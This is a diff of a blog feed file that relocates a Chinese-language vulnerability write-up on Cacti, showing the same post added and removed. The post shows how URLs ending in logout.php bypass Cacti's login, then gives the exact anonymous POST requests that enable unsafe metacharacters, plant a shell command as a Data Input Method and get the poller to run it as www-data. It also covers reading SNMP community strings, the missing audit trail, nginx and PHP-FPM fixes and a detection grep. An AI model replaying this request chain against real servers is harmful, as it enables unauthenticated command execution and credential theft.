@@ -666,6 +666,85 @@
       </tags>
   </entry>
   <entry>
+    <title>Cacti 的登出豁免不挑页面：免登录能一路走到 poller 命令执行</title>
+    <url>/2026/12/29/cacti-logout-exempt-any-page-anonymous-poller-rce/</url>
+    <content><![CDATA[<h2 id="一个尾巴串起整排-console-页面"><a class="anchor" href="#一个尾巴串起整排-console-页面">#</a> 一个尾巴串起整排 Console 页面</h2>
+<p>前一篇里，nginx 的 php location 没有文件存在性检查时， <code>/cacti/user_admin.php/logout.php/</code>  会让  <code>include/auth.php</code>  第 58 行的登出豁免跳过登录检查，四个请求就能建出一个管理员。这篇接着往下做一件事：把 URL 里的  <code>user_admin.php</code>  换成别的页面名。</p>
+<p>结果比预想的远。那个豁免只看  <code>get_current_page()</code>  的返回值，它来自  <code>basename($_SERVER['SCRIPT_NAME'])</code> ，只要 URL 的尾巴是  <code>logout.php</code> （或者  <code>auth_changepassword.php</code> ）， <code>auth.php</code>  就直接  <code>return true</code> ，后面的登录检查、权限检查全部不执行。Console 里每一个 PHP 页面都能这样匿名打开，其中包括 settings.php 的保存接口。</p>
+<p>既然是同一个洞，那就再往下走一步：匿名 POST 改掉  <code>allow_unsafe_metachars</code> ，匿名建一个 Data Input Method 和它的 Data Template、Data Source，等 poller 跑一轮，服务器上的 www-data 就执行了指定的命令。全程没有登录，也没有创建管理员账号。</p>
+<a id="more"></a>
+<h2 id="免登录的不只-user_adminphp"><a class="anchor" href="#免登录的不只-user_adminphp">#</a> 免登录的不只 user_admin.php</h2>
+<p>同一个 requests.Session，一次都没往 index.php 发过登录表单，逐一请求：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /cacti/settings.php/logout.php/?tab=general        → 200  92027  Console &gt; Logout</span><br><span class="line">GET /cacti/data_input.php/logout.php/?action=edit      → 200  20582  Console &gt; Logout</span><br><span class="line">GET /cacti/host.php/logout.php/?action=edit&amp;id=1       → 200  57436  Console &gt; Logout</span><br><span class="line">GET /cacti/user_admin.php/logout.php/                  → 200  26482  Console &gt; Logout</span><br><span class="line">GET /cacti/user_admin.php/auth_changepassword.php/     → 200  26677  Console &gt; Auth Changepassword</span><br></pre></td></tr></table></figure>
+<p>auth.php 第 58 行那一行写的是两个文件名：</p>
+<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (get_current_page() == <span class="string">&#x27;logout.php&#x27;</span> || get_current_page() == <span class="string">&#x27;auth_changepassword.php&#x27;</span>) &#123;</span><br><span class="line">	<span class="keyword">return</span> <span class="literal">true</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>return true</code>  是 include 的返回值，auth.php 后面关于会话、realm、权限的代码都不再执行。页面本身没有第二道判断，拿到 200 的 settings.php 已经在打印 Site Security 那一栏的复选框了。</p>
+<p>同一套 URL 套在 data_templates.php、data_sources.php、utilities.php 上同样是 200，标题都显示 Console &gt; Logout。把尾巴换成  <code>auth_changepassword.php</code>  结果一样： <code>/cacti/user_admin.php/auth_changepassword.php/</code>  返回 200，标题是 Console &gt; Auth Changepassword，页面里有三条  <code>user_edit</code>  链接。豁免认的是文件名，不是页面本身。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578832161-dna3h-fig1_pathinfo_exempt.png?v=3" alt="匿名访问 settings.php 的一条路径" /></p>
+<h2 id="匿名改设置"><a class="anchor" href="#匿名改设置">#</a> 匿名改设置</h2>
+<p>读得到不等于写得进。settings.php 的  <code>save</code>  分支在  <code>include/auth.php</code>  之后没有别的用户判断，只要 CSRF token 对得上就写库，而 token 就印在同一个匿名 200 响应里。把  <code>tab=general</code>  那一页的表单字段照抄，勾上 Site Security 里的 Allow Unsafe Metacharacters in Data Input Methods：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/cacti/settings.php/logout.php/</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Content-Type</span>: application/x-www-form-urlencoded</span><br><span class="line"></span><br><span class="line">__csrf_magic=sid:...&amp;tab=general&amp;action=save&amp;...&amp;allow_unsafe_metachars=on</span><br><span class="line">→ 302  Location: settings.php?tab=general</span><br></pre></td></tr></table></figure>
+<p>之后 settings 表里的值：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">mysql&gt; select name,value from settings where name=&#x27;allow_unsafe_metachars&#x27;;</span><br><span class="line">+-------------------------+------+</span><br><span class="line">| name                    | value |</span><br><span class="line">+-------------------------+------+</span><br><span class="line">| allow_unsafe_metachars  | on    |</span><br><span class="line">+-------------------------+------+</span><br></pre></td></tr></table></figure>
+<p>这一步没有点任何页面按钮，纯表单字段拼接，返回的 302 和人工点保存时一样。它把  <code>cacti_input_string_is_safe()</code>  的元字符检查短路了。它在  <code>lib/functions.php</code>  第 7416 行，检查到  <code>read_config_option('allow_unsafe_metachars') == 'on'</code>  就放行。拿到这个开关以后，Data Input Method 的 input_string 就可以带引号和管道符。</p>
+<h2 id="建一条-data-input-method让-poller-去跑"><a class="anchor" href="#建一条-data-input-method让-poller-去跑">#</a> 建一条 Data Input Method，让 poller 去跑</h2>
+<p>接下来的三个 POST 都走同样的尾巴，参数就是表单原来的字段：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line">POST /cacti/data_input.php/logout.php/</span><br><span class="line">  name=qa4_anon_di&amp;type_id=1&amp;input_string=/bin/sh -c &#x27;id | tee /tmp/cacti4_anon_chain&#x27;</span><br><span class="line">  → 302 data_input.php?header=false&amp;action=edit&amp;id=13</span><br><span class="line"></span><br><span class="line">POST /cacti/data_templates.php/logout.php/?action=template_edit</span><br><span class="line">  template_name=qa4_anon_dt&amp;data_input_id=13&amp;name=qa4_anon&amp;data_source_name=qa4_anon&amp;active=on</span><br><span class="line">  → 302 data_templates.php?header=false&amp;action=template_edit&amp;id=7</span><br><span class="line"></span><br><span class="line">POST /cacti/data_sources.php/logout.php/?action=ds_edit</span><br><span class="line">  data_template_id=7&amp;host_id=1</span><br><span class="line">  → 302 data_sources.php?header=false&amp;action=ds_edit&amp;id=6&amp;host_id=1</span><br></pre></td></tr></table></figure>
+<p>poller_item 自动多出一行：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">local_data_id  action  arg1</span><br><span class="line">6              1       /bin/sh -c &#x27;id | tee /tmp/cacti4_anon_chain&#x27;</span><br></pre></td></tr></table></figure>
+<p>poller 平时由 cron 跑  <code>poller.php</code> （内部调 cmd.php），等一轮就行；这里直接以 www-data 跑一次：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ runuser -u www-data -- php cmd.php</span><br><span class="line">Total[0.0487] Time: 0.0498 s, Poller: 1, Threads: N/A, Devices: 1, Items: 6, Errors: 1</span><br><span class="line"></span><br><span class="line">$ cat /tmp/cacti4_anon_chain</span><br><span class="line">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span><br></pre></td></tr></table></figure>
+<p>从空会话到 www-data 的命令执行，一共四个 POST，中间没有任何一次登录，也没有创建管理员账号。前篇那四个建管理员的请求，在走这条路的条件下可以整个省掉。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578836408-th3zl-fig2_anon_chain.png?v=3" alt="四个匿名 POST 之后 poller 执行" /></p>
+<h2 id="poller-为什么会执行这条-input_string"><a class="anchor" href="#poller-为什么会执行这条-input_string">#</a> poller 为什么会执行这条 input_string</h2>
+<p>Cacti 的采集模型里，Data Input Method 就是一条要执行的命令加若干占位符。type_id=1 是 Script/Command，poller 从 poller_item 里读出一行 arg1，交给  <code>exec_poll()</code>  执行（ <code>lib/poller.php</code>  第 32 行，用 popen 打开这个字符串），调用点在 cmd.php 第 717 行。所以只要能让 data_input 和 poller_item 落库，就能让 poller 跑任意命令；挡在中间的限制只剩 input_string 的元字符检查，而那个开关匿名就能改。</p>
+<p>换个角度也一样：即便先按前篇建出一个管理员，他在 Console 里能点的也只有同一条 Data Input Method，末尾还是 poller 执行。这条链的终点没变，变的是起点不再需要账号。</p>
+<h2 id="关掉开关也拦不住"><a class="anchor" href="#关掉开关也拦不住">#</a> 关掉开关也拦不住</h2>
+<p>把  <code>allow_unsafe_metachars</code>  关回去再试，带元字符的 input_string 会被拒，页面提示  <code>Input string contains dangerous shell characters</code> ， <code>data_input</code>  里没有新行。</p>
+<p>但  <code>cacti_input_string_is_safe()</code>  只拦元字符。换一条不带任何 shell 元字符的 input_string：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">/usr/bin/touch /tmp/cacti4_nometa2</span><br></pre></td></tr></table></figure>
+<p>保存成功（ <code>data_input</code>  id=14），照上面建模板、数据源，poller 跑完， <code>/tmp/cacti4_nometa2</code>  出现，属主 www-data。这个开关管的是「命令行里能不能带管道和引号」，不是「能不能让 poller 跑程序」。要跑复杂的东西，写个脚本传上去再用无元字符的 argv 调它即可。</p>
+<h2 id="五组配置对照"><a class="anchor" href="#五组配置对照">#</a> 五组配置对照</h2>
+<p>固定同一个匿名请求  <code>GET /cacti/user_admin.php/logout.php/</code> ，只改 nginx、php-fpm 或补丁其中一处：</p>
+<ul>
+<li>CentOS Stream 9 的 php.conf 原文（贪婪 split、无文件检查、fix_pathinfo=1）：200，Console &gt; Logout</li>
+<li>location 里加  <code>try_files $fastcgi_script_name =404;</code> ：404</li>
+<li>php-fpm 池里  <code>php_admin_value[cgi.fix_pathinfo] = 0</code> ：404，响应体 25 字节  <code>No input file specified.</code></li>
+<li><code>fastcgi_split_path_info</code>  改成非贪婪  <code>^(.+?\.(?:php|phar))(/.*)$</code> ：200，Login to Cacti</li>
+<li>打上 PR #10208 的 get_current_page 补丁（ <code>SCRIPT_FILENAME</code>  优先）：200，Login to Cacti</li>
+</ul>
+<p>能拦住的几种，都是让  <code>SCRIPT_FILENAME</code>  和真实执行的脚本对上，或者让 Cacti 不再看  <code>SCRIPT_NAME</code> 。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578840759-s9otc-fig3_controls.png?v=3" alt="五组配置与开关对照" /></p>
+<h2 id="hostphp-里的-snmp-community"><a class="anchor" href="#hostphp-里的-snmp-community">#</a> host.php 里的 SNMP community</h2>
+<p>给 host 1 设一个 community 再读。免登录读 host.php 也顺手： <code>GET /cacti/host.php/logout.php/?action=edit&amp;id=1</code>  的 HTML 里，</p>
+<figure class="highlight html"><table><tr><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&#x27;text&#x27;</span> <span class="attr">...</span> <span class="attr">name</span>=<span class="string">&#x27;snmp_community&#x27;</span> <span class="attr">size</span>=<span class="string">&#x27;20&#x27;</span> <span class="attr">maxlength</span>=<span class="string">&#x27;100&#x27;</span> <span class="attr">value</span>=<span class="string">&#x27;qa4-snmp-canary-4c1e&#x27;</span>&gt;</span></span><br></pre></td></tr></table></figure>
+<p>host 表里的 snmp_community 是明文存的（SNMP v1/v2c 的 community 本来当口令用），编辑页直接把它印在 value 里。SNMP v3 的 snmp_password 是 password 输入框，value 为空，读不到。真正配了 SNMP 的站点，一个匿名 GET 就能把每台设备的 community 读走。</p>
+<h2 id="审计表里的空白"><a class="anchor" href="#审计表里的空白">#</a> 审计表里的空白</h2>
+<p>整条链跑完（匿名改设置、建 data_input 13、data_template 7、data_local 6，poller 也跑过）之后：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">mysql&gt; select count(*) from user_log;</span><br><span class="line">0</span><br></pre></td></tr></table></figure>
+<p><code>user_log</code>  只在登录成功或失败时由  <code>lib/auth.php</code>  写一行，匿名请求没有会话用户，什么都不落。cacti.log 里也没有 data_input 的名字（grep  <code>qa4_anon_di</code>  是 0），只有 30 条  <code>Undefined array key &quot;sess_user_id&quot;</code>  的 PHP warning。匿名打开 utilities.php 的 view_user_log 页面，19 KB 的页面上同样一行记录都没有。这些请求唯一的足迹是 nginx 的 access log；只看 Cacti 自己的审计页，这条链等于没发生过。要事后追，得去翻 access log 里 /cacti/*.php/logout.php/ 这种带两个文件名的路径。</p>
+<h2 id="尾巴的来路与修法"><a class="anchor" href="#尾巴的来路与修法">#</a> 尾巴的来路与修法</h2>
+<p><code>get_current_page()</code>  在 2018 年之前用的是  <code>$_SERVER['PHP_SELF']</code> 。d76f925（CVE-2018-10059，Path-Based XSS）那一次把它换成了  <code>SCRIPT_NAME</code> ：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"> function get_current_page($basename = true) &#123;</span><br><span class="line"><span class="deletion">-	if (isset($_SERVER[&#x27;PHP_SELF&#x27;]) &amp;&amp; $_SERVER[&#x27;PHP_SELF&#x27;] != &#x27;&#x27;) &#123;</span></span><br><span class="line"><span class="deletion">-		if ($basename) &#123;</span></span><br><span class="line"><span class="deletion">-			return basename($_SERVER[&#x27;PHP_SELF&#x27;]);</span></span><br><span class="line"><span class="addition">+	if (isset($_SERVER[&#x27;SCRIPT_NAME&#x27;]) &amp;&amp; $_SERVER[&#x27;SCRIPT_NAME&#x27;] != &#x27;&#x27;) &#123;</span></span><br><span class="line"><span class="addition">+		if ($basename) &#123;</span></span><br><span class="line"><span class="addition">+			return basename($_SERVER[&#x27;SCRIPT_NAME&#x27;]);</span></span><br></pre></td></tr></table></figure>
+<p>XSS 是没有了，但 SCRIPT_NAME 照样会把 URL 里的 path info 带进 PHP， <code>basename()</code>  的结果依然能被 URL 改写。PR #10208 把判断换成  <code>SCRIPT_FILENAME</code> （PHP-FPM 已经把它改写成真正执行的文件），打上之后这批匿名请求都变回 200 Login to Cacti。</p>
+<div class="note warning">
+<p>nginx 的 php location 里补  <code>try_files $fastcgi_script_name =404;</code>  或  <code>if (!-f $document_root$fastcgi_script_name) &#123; return 404; &#125;</code> ，php-fpm 池把  <code>cgi.fix_pathinfo</code>  设成 0。要查自家站有没有踩中，翻 access.log 里同时出现两个  <code>.php</code>  的路径： <code>grep -E '\.php/.*\.php' access.log</code> 。</p>
+</div>
+<p>前篇：<a href="https://blog.wxl.pw/2026/12/28/cacti-nginx-pathinfo-logout-exempt-anonymous-admin/">https://blog.wxl.pw/2026/12/28/cacti-nginx-pathinfo-logout-exempt-anonymous-admin/</a></p>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>RCE</tag>
+        <tag>漏洞分析</tag>
+        <tag>授权绕过</tag>
+        <tag>Cacti</tag>
+        <tag>nginx</tag>
+        <tag>PHP-FPM</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>BlueZ SDP 序列化少算 2 字节导致的堆越界（CVE-2026-159595）</title>
     <url>/2026/12/25/bluez-sdp-two-pass-serializer-heap-overflow-cve-2026-159595/</url>
     <content><![CDATA[<p>12 月 24 日，Red Hat 公开了 BlueZ 的一条堆越界写漏洞 CVE-2026-159595（GHSA-63w5-4736-wjq8，CVSS 3.1 5.8，AV:L，CWE-787）。问题出在 SDP 记录序列化器  <code>sdp_gen_record_pdu()</code> ：第一趟只数字节，第二趟真写，中间漏算了一个 2 字节的外层 sequence 头；写趟的容量检查又排在补这 2 字节之前，所以「单属性为 scalar 或 string」的记录会往堆缓冲区末尾多写 2 个字节。如果记录大到需要把 SEQ8 头提升成 SEQ16，还会再多写出 1 个字节。</p>
@@ -828,85 +907,6 @@
       </tags>
   </entry>
   <entry>
-    <title>Cacti 的登出豁免不挑页面：免登录能一路走到 poller 命令执行</title>
-    <url>/2026/12/29/cacti-logout-exempt-any-page-anonymous-poller-rce/</url>
-    <content><![CDATA[<h2 id="一个尾巴串起整排-console-页面"><a class="anchor" href="#一个尾巴串起整排-console-页面">#</a> 一个尾巴串起整排 Console 页面</h2>
-<p>前一篇里，nginx 的 php location 没有文件存在性检查时， <code>/cacti/user_admin.php/logout.php/</code>  会让  <code>include/auth.php</code>  第 58 行的登出豁免跳过登录检查，四个请求就能建出一个管理员。这篇接着往下做一件事：把 URL 里的  <code>user_admin.php</code>  换成别的页面名。</p>
-<p>结果比预想的远。那个豁免只看  <code>get_current_page()</code>  的返回值，它来自  <code>basename($_SERVER['SCRIPT_NAME'])</code> ，只要 URL 的尾巴是  <code>logout.php</code> （或者  <code>auth_changepassword.php</code> ）， <code>auth.php</code>  就直接  <code>return true</code> ，后面的登录检查、权限检查全部不执行。Console 里每一个 PHP 页面都能这样匿名打开，其中包括 settings.php 的保存接口。</p>
-<p>既然是同一个洞，那就再往下走一步：匿名 POST 改掉  <code>allow_unsafe_metachars</code> ，匿名建一个 Data Input Method 和它的 Data Template、Data Source，等 poller 跑一轮，服务器上的 www-data 就执行了指定的命令。全程没有登录，也没有创建管理员账号。</p>
-<a id="more"></a>
-<h2 id="免登录的不只-user_adminphp"><a class="anchor" href="#免登录的不只-user_adminphp">#</a> 免登录的不只 user_admin.php</h2>
-<p>同一个 requests.Session，一次都没往 index.php 发过登录表单，逐一请求：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">GET /cacti/settings.php/logout.php/?tab=general        → 200  92027  Console &gt; Logout</span><br><span class="line">GET /cacti/data_input.php/logout.php/?action=edit      → 200  20582  Console &gt; Logout</span><br><span class="line">GET /cacti/host.php/logout.php/?action=edit&amp;id=1       → 200  57436  Console &gt; Logout</span><br><span class="line">GET /cacti/user_admin.php/logout.php/                  → 200  26482  Console &gt; Logout</span><br><span class="line">GET /cacti/user_admin.php/auth_changepassword.php/     → 200  26677  Console &gt; Auth Changepassword</span><br></pre></td></tr></table></figure>
-<p>auth.php 第 58 行那一行写的是两个文件名：</p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="keyword">if</span> (get_current_page() == <span class="string">&#x27;logout.php&#x27;</span> || get_current_page() == <span class="string">&#x27;auth_changepassword.php&#x27;</span>) &#123;</span><br><span class="line">	<span class="keyword">return</span> <span class="literal">true</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p><code>return true</code>  是 include 的返回值，auth.php 后面关于会话、realm、权限的代码都不再执行。页面本身没有第二道判断，拿到 200 的 settings.php 已经在打印 Site Security 那一栏的复选框了。</p>
-<p>同一套 URL 套在 data_templates.php、data_sources.php、utilities.php 上同样是 200，标题都显示 Console &gt; Logout。把尾巴换成  <code>auth_changepassword.php</code>  结果一样： <code>/cacti/user_admin.php/auth_changepassword.php/</code>  返回 200，标题是 Console &gt; Auth Changepassword，页面里有三条  <code>user_edit</code>  链接。豁免认的是文件名，不是页面本身。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578832161-dna3h-fig1_pathinfo_exempt.png?v=3" alt="匿名访问 settings.php 的一条路径" /></p>
-<h2 id="匿名改设置"><a class="anchor" href="#匿名改设置">#</a> 匿名改设置</h2>
-<p>读得到不等于写得进。settings.php 的  <code>save</code>  分支在  <code>include/auth.php</code>  之后没有别的用户判断，只要 CSRF token 对得上就写库，而 token 就印在同一个匿名 200 响应里。把  <code>tab=general</code>  那一页的表单字段照抄，勾上 Site Security 里的 Allow Unsafe Metacharacters in Data Input Methods：</p>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="keyword">POST</span> <span class="string">/cacti/settings.php/logout.php/</span> HTTP/1.1</span><br><span class="line"><span class="attribute">Content-Type</span>: application/x-www-form-urlencoded</span><br><span class="line"></span><br><span class="line">__csrf_magic=sid:...&amp;tab=general&amp;action=save&amp;...&amp;allow_unsafe_metachars=on</span><br><span class="line">→ 302  Location: settings.php?tab=general</span><br></pre></td></tr></table></figure>
-<p>之后 settings 表里的值：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">mysql&gt; select name,value from settings where name=&#x27;allow_unsafe_metachars&#x27;;</span><br><span class="line">+-------------------------+------+</span><br><span class="line">| name                    | value |</span><br><span class="line">+-------------------------+------+</span><br><span class="line">| allow_unsafe_metachars  | on    |</span><br><span class="line">+-------------------------+------+</span><br></pre></td></tr></table></figure>
-<p>这一步没有点任何页面按钮，纯表单字段拼接，返回的 302 和人工点保存时一样。它把  <code>cacti_input_string_is_safe()</code>  的元字符检查短路了。它在  <code>lib/functions.php</code>  第 7416 行，检查到  <code>read_config_option('allow_unsafe_metachars') == 'on'</code>  就放行。拿到这个开关以后，Data Input Method 的 input_string 就可以带引号和管道符。</p>
-<h2 id="建一条-data-input-method让-poller-去跑"><a class="anchor" href="#建一条-data-input-method让-poller-去跑">#</a> 建一条 Data Input Method，让 poller 去跑</h2>
-<p>接下来的三个 POST 都走同样的尾巴，参数就是表单原来的字段：</p>
-<figure class="highlight"><table><tr><td class="code"><pre><span class="line">POST /cacti/data_input.php/logout.php/</span><br><span class="line">  name=qa4_anon_di&amp;type_id=1&amp;input_string=/bin/sh -c &#x27;id | tee /tmp/cacti4_anon_chain&#x27;</span><br><span class="line">  → 302 data_input.php?header=false&amp;action=edit&amp;id=13</span><br><span class="line"></span><br><span class="line">POST /cacti/data_templates.php/logout.php/?action=template_edit</span><br><span class="line">  template_name=qa4_anon_dt&amp;data_input_id=13&amp;name=qa4_anon&amp;data_source_name=qa4_anon&amp;active=on</span><br><span class="line">  → 302 data_templates.php?header=false&amp;action=template_edit&amp;id=7</span><br><span class="line"></span><br><span class="line">POST /cacti/data_sources.php/logout.php/?action=ds_edit</span><br><span class="line">  data_template_id=7&amp;host_id=1</span><br><span class="line">  → 302 data_sources.php?header=false&amp;action=ds_edit&amp;id=6&amp;host_id=1</span><br></pre></td></tr></table></figure>
-<p>poller_item 自动多出一行：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">local_data_id  action  arg1</span><br><span class="line">6              1       /bin/sh -c &#x27;id | tee /tmp/cacti4_anon_chain&#x27;</span><br></pre></td></tr></table></figure>
-<p>poller 平时由 cron 跑  <code>poller.php</code> （内部调 cmd.php），等一轮就行；这里直接以 www-data 跑一次：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">$ runuser -u www-data -- php cmd.php</span><br><span class="line">Total[0.0487] Time: 0.0498 s, Poller: 1, Threads: N/A, Devices: 1, Items: 6, Errors: 1</span><br><span class="line"></span><br><span class="line">$ cat /tmp/cacti4_anon_chain</span><br><span class="line">uid=33(www-data) gid=33(www-data) groups=33(www-data)</span><br></pre></td></tr></table></figure>
-<p>从空会话到 www-data 的命令执行，一共四个 POST，中间没有任何一次登录，也没有创建管理员账号。前篇那四个建管理员的请求，在走这条路的条件下可以整个省掉。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578836408-th3zl-fig2_anon_chain.png?v=3" alt="四个匿名 POST 之后 poller 执行" /></p>
-<h2 id="poller-为什么会执行这条-input_string"><a class="anchor" href="#poller-为什么会执行这条-input_string">#</a> poller 为什么会执行这条 input_string</h2>
-<p>Cacti 的采集模型里，Data Input Method 就是一条要执行的命令加若干占位符。type_id=1 是 Script/Command，poller 从 poller_item 里读出一行 arg1，交给  <code>exec_poll()</code>  执行（ <code>lib/poller.php</code>  第 32 行，用 popen 打开这个字符串），调用点在 cmd.php 第 717 行。所以只要能让 data_input 和 poller_item 落库，就能让 poller 跑任意命令；挡在中间的限制只剩 input_string 的元字符检查，而那个开关匿名就能改。</p>
-<p>换个角度也一样：即便先按前篇建出一个管理员，他在 Console 里能点的也只有同一条 Data Input Method，末尾还是 poller 执行。这条链的终点没变，变的是起点不再需要账号。</p>
-<h2 id="关掉开关也拦不住"><a class="anchor" href="#关掉开关也拦不住">#</a> 关掉开关也拦不住</h2>
-<p>把  <code>allow_unsafe_metachars</code>  关回去再试，带元字符的 input_string 会被拒，页面提示  <code>Input string contains dangerous shell characters</code> ， <code>data_input</code>  里没有新行。</p>
-<p>但  <code>cacti_input_string_is_safe()</code>  只拦元字符。换一条不带任何 shell 元字符的 input_string：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">/usr/bin/touch /tmp/cacti4_nometa2</span><br></pre></td></tr></table></figure>
-<p>保存成功（ <code>data_input</code>  id=14），照上面建模板、数据源，poller 跑完， <code>/tmp/cacti4_nometa2</code>  出现，属主 www-data。这个开关管的是「命令行里能不能带管道和引号」，不是「能不能让 poller 跑程序」。要跑复杂的东西，写个脚本传上去再用无元字符的 argv 调它即可。</p>
-<h2 id="五组配置对照"><a class="anchor" href="#五组配置对照">#</a> 五组配置对照</h2>
-<p>固定同一个匿名请求  <code>GET /cacti/user_admin.php/logout.php/</code> ，只改 nginx、php-fpm 或补丁其中一处：</p>
-<ul>
-<li>CentOS Stream 9 的 php.conf 原文（贪婪 split、无文件检查、fix_pathinfo=1）：200，Console &gt; Logout</li>
-<li>location 里加  <code>try_files $fastcgi_script_name =404;</code> ：404</li>
-<li>php-fpm 池里  <code>php_admin_value[cgi.fix_pathinfo] = 0</code> ：404，响应体 25 字节  <code>No input file specified.</code></li>
-<li><code>fastcgi_split_path_info</code>  改成非贪婪  <code>^(.+?\.(?:php|phar))(/.*)$</code> ：200，Login to Cacti</li>
-<li>打上 PR #10208 的 get_current_page 补丁（ <code>SCRIPT_FILENAME</code>  优先）：200，Login to Cacti</li>
-</ul>
-<p>能拦住的几种，都是让  <code>SCRIPT_FILENAME</code>  和真实执行的脚本对上，或者让 Cacti 不再看  <code>SCRIPT_NAME</code> 。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798578840759-s9otc-fig3_controls.png?v=3" alt="五组配置与开关对照" /></p>
-<h2 id="hostphp-里的-snmp-community"><a class="anchor" href="#hostphp-里的-snmp-community">#</a> host.php 里的 SNMP community</h2>
-<p>给 host 1 设一个 community 再读。免登录读 host.php 也顺手： <code>GET /cacti/host.php/logout.php/?action=edit&amp;id=1</code>  的 HTML 里，</p>
-<figure class="highlight html"><table><tr><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&#x27;text&#x27;</span> <span class="attr">...</span> <span class="attr">name</span>=<span class="string">&#x27;snmp_community&#x27;</span> <span class="attr">size</span>=<span class="string">&#x27;20&#x27;</span> <span class="attr">maxlength</span>=<span class="string">&#x27;100&#x27;</span> <span class="attr">value</span>=<span class="string">&#x27;qa4-snmp-canary-4c1e&#x27;</span>&gt;</span></span><br></pre></td></tr></table></figure>
-<p>host 表里的 snmp_community 是明文存的（SNMP v1/v2c 的 community 本来当口令用），编辑页直接把它印在 value 里。SNMP v3 的 snmp_password 是 password 输入框，value 为空，读不到。真正配了 SNMP 的站点，一个匿名 GET 就能把每台设备的 community 读走。</p>
-<h2 id="审计表里的空白"><a class="anchor" href="#审计表里的空白">#</a> 审计表里的空白</h2>
-<p>整条链跑完（匿名改设置、建 data_input 13、data_template 7、data_local 6，poller 也跑过）之后：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">mysql&gt; select count(*) from user_log;</span><br><span class="line">0</span><br></pre></td></tr></table></figure>
-<p><code>user_log</code>  只在登录成功或失败时由  <code>lib/auth.php</code>  写一行，匿名请求没有会话用户，什么都不落。cacti.log 里也没有 data_input 的名字（grep  <code>qa4_anon_di</code>  是 0），只有 30 条  <code>Undefined array key &quot;sess_user_id&quot;</code>  的 PHP warning。匿名打开 utilities.php 的 view_user_log 页面，19 KB 的页面上同样一行记录都没有。这些请求唯一的足迹是 nginx 的 access log；只看 Cacti 自己的审计页，这条链等于没发生过。要事后追，得去翻 access log 里 /cacti/*.php/logout.php/ 这种带两个文件名的路径。</p>
-<h2 id="尾巴的来路与修法"><a class="anchor" href="#尾巴的来路与修法">#</a> 尾巴的来路与修法</h2>
-<p><code>get_current_page()</code>  在 2018 年之前用的是  <code>$_SERVER['PHP_SELF']</code> 。d76f925（CVE-2018-10059，Path-Based XSS）那一次把它换成了  <code>SCRIPT_NAME</code> ：</p>
-<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"> function get_current_page($basename = true) &#123;</span><br><span class="line"><span class="deletion">-	if (isset($_SERVER[&#x27;PHP_SELF&#x27;]) &amp;&amp; $_SERVER[&#x27;PHP_SELF&#x27;] != &#x27;&#x27;) &#123;</span></span><br><span class="line"><span class="deletion">-		if ($basename) &#123;</span></span><br><span class="line"><span class="deletion">-			return basename($_SERVER[&#x27;PHP_SELF&#x27;]);</span></span><br><span class="line"><span class="addition">+	if (isset($_SERVER[&#x27;SCRIPT_NAME&#x27;]) &amp;&amp; $_SERVER[&#x27;SCRIPT_NAME&#x27;] != &#x27;&#x27;) &#123;</span></span><br><span class="line"><span class="addition">+		if ($basename) &#123;</span></span><br><span class="line"><span class="addition">+			return basename($_SERVER[&#x27;SCRIPT_NAME&#x27;]);</span></span><br></pre></td></tr></table></figure>
-<p>XSS 是没有了，但 SCRIPT_NAME 照样会把 URL 里的 path info 带进 PHP， <code>basename()</code>  的结果依然能被 URL 改写。PR #10208 把判断换成  <code>SCRIPT_FILENAME</code> （PHP-FPM 已经把它改写成真正执行的文件），打上之后这批匿名请求都变回 200 Login to Cacti。</p>
-<div class="note warning">
-<p>nginx 的 php location 里补  <code>try_files $fastcgi_script_name =404;</code>  或  <code>if (!-f $document_root$fastcgi_script_name) &#123; return 404; &#125;</code> ，php-fpm 池把  <code>cgi.fix_pathinfo</code>  设成 0。要查自家站有没有踩中，翻 access.log 里同时出现两个  <code>.php</code>  的路径： <code>grep -E '\.php/.*\.php' access.log</code> 。</p>
-</div>
-<p>前篇：<a href="https://blog.wxl.pw/2026/12/28/cacti-nginx-pathinfo-logout-exempt-anonymous-admin/">https://blog.wxl.pw/2026/12/28/cacti-nginx-pathinfo-logout-exempt-anonymous-admin/</a></p>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>RCE</tag>
-        <tag>漏洞分析</tag>
-        <tag>授权绕过</tag>
-        <tag>Cacti</tag>
-        <tag>nginx</tag>
-        <tag>PHP-FPM</tag>
-      </tags>
-  </entry>
-  <entry>
